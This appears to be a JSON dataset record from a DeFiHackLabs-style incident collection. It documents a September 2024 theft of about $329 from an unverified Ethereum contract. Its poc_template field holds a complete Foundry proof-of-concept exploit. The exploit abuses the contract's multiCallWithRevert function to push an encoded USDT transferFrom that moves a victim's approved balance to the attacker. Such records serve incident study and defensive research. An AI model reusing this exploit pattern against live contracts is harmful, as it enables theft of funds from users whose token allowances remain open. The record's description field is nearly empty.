@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20240901_unverified16",
+  "slug": "unverified16d0_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "unverified_16d0",
+  "attack_date": "2024-09-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code :",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\naddress constant TetherToken = 0xdAC17F958D2ee523a2206206994597C13D831ec7;\naddress constant attacker = 0x101723dEf8695f5bb8D5d4AA70869c10b5Ff6340;\naddress constant addr1 = 0x16D0DC96c1BdF283Ce1FF10E01924Ac76B06c95c;\naddress constant addr2 = 0x2C45a940Db1F16caA1B6bD73725Ea4A3ac6c871B;\n\n// @KeyInfo - Total Lost : $329\n// Attacker : https://etherscan.com/address/0x101723def8695f5bb8d5d4aa70869c10b5ff6340\n// Attack Contract : https://etherscan.io/address/0x0bf3ceaef75e4904ca08ff42f0d83e89b16c30b2\n// Vulnerable Contract : https://etherscan.io/address/0x16d0dc96c1bdf283ce1ff10e01924ac76b06c95c\n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0xf5f251fd4ed77e24d803d8241e2e852f0781a145891411dd4eb45306eacf12a8\n\n// @Info\n// Vulnerable Contract Code : \n\n// @Analysis\n// Post-mortem : https://x.com/TenArmorAlert/status/1831511554619273630\n// Twitter Guy : https://x.com/TenArmorAlert/status/1831511554619273630\n// Hacking God : N/A\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 20677976-1);\n    }\n    \n    function testPoC() public {\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", IERC20(0xdAC17F958D2ee523a2206206994597C13D831ec7).balanceOf(attacker), 18);\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC();\n        attC.attack();\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", IERC20(0xdAC17F958D2ee523a2206206994597C13D831ec7).balanceOf(attacker), 18);\n    }\n}\n\n// 0x0Bf3ceAEf75e4904Ca08Ff42F0D83E89b16C30b2\ncontract AttackerC {\n    function attack() public {\n        uint256 bal = ITetherToken(TetherToken).balanceOf(addr2);\n        uint256 allw = ITetherToken(TetherToken).allowance(addr2, addr1);\n        if (bal < allw) {\n            if (bal > 0) {\n                bytes[] memory calls = new bytes[](1);\n                // transferFrom(addr2, tx.origin, bal)\n                calls[0] = abi.encode(\n                    bytes4(0x23b872dd),\n                    addr2,\n                    tx.origin,\n                    bal\n                );\n                // multiCallWithRevert(address token, bytes[] calldata data)\n                (bool ok, ) = addr1.call(\n                    abi.encodeWithSignature(\n                        \"multiCallWithRevert(address,bytes[])\",\n                        TetherToken,\n                        calls\n                    )\n                );\n                require(ok, \"multiCallWithRevert failed\");\n            }\n        }\n    }\n}\n\ninterface ITetherToken {\n\tfunction allowance(address, address) external returns (uint256);\n\tfunction balanceOf(address) external returns (uint256); \n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-09/unverified_16d0.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/TenArmorAlert/status/1831511554619273630"
+    ]
+  }
+}
